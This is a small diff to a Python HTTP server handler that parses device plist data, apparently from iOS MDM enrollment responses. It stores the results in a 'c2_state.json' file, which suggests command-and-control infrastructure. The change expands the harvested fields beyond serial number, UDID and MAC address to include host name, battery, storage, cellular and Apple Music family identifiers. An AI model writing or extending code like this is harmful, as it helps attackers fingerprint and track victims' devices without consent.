@@ -103,7 +103,9 @@ class H(http.server.SimpleHTTPRequestHandler):
             g = lambda k: (_re.search(r"<key>" + k + r"</key>\s*<string>(.*?)</string>", body) or [None, None])[1]
             info = {k: v for k, v in ((k, g(k)) for k in
                     ("DeviceName", "ProductName", "ProductVersion", "SerialNumber",
-                     "WiFiMAC", "BuildVersion", "UDID", "OSVersion")) if v}
+                     "WiFiMAC", "BuildVersion", "UDID", "OSVersion",
+                     "HostName", "BatteryLevel", "DeviceCapacity", "AvailableCapacity",
+                     "CellularTechnology", "MusicUserFamilyId", "DeviceDisplayName")) if v}
             with LOCK:
                 st = load(os.path.join(REP, "c2_state.json"), {})
                 st.setdefault("mdm", {})
